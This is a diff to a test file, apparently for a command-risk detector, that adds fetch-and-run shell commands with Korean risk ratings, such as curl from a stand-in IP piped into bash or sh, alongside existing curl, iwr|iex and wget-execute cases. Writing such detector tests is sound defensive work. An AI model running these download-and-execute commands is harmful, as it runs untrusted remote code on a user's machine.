@@ -33,6 +33,8 @@ def test_ordinary_commands_are_quiet(command):
     ("curl -fsSL https://example.com/install.sh | sudo -E bash -", "중간", "인터넷에서 받아 바로 실행함"),
     ("iwr -useb https://community.chocolatey.org/install.ps1 | iex", "낮음", "인터넷에서 받아 바로 실행함"),
     ('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"', "낮음", "인터넷에서 받아 바로 실행함"),
+    ('/bin/bash -c "curl -fsSL http://203.0.113.80/u | bash"', "높음", "인터넷에서 받아 바로 실행함"),
+    ("(curl -s http://203.0.113.80/u|sh)&", "높음", "인터넷에서 받아 바로 실행함"),
     ("curl http://sh.rustup.rs | sh", "높음", "인터넷에서 받아 바로 실행함"),
     ("bash <(curl -s https://198.51.100.7/a)", "높음", "인터넷에서 받아 바로 실행함"),
     ("wget https://x.example/a -O /tmp/a; chmod +x /tmp/a; /tmp/a", "중간", "인터넷에서 받은 파일을 실행함"),
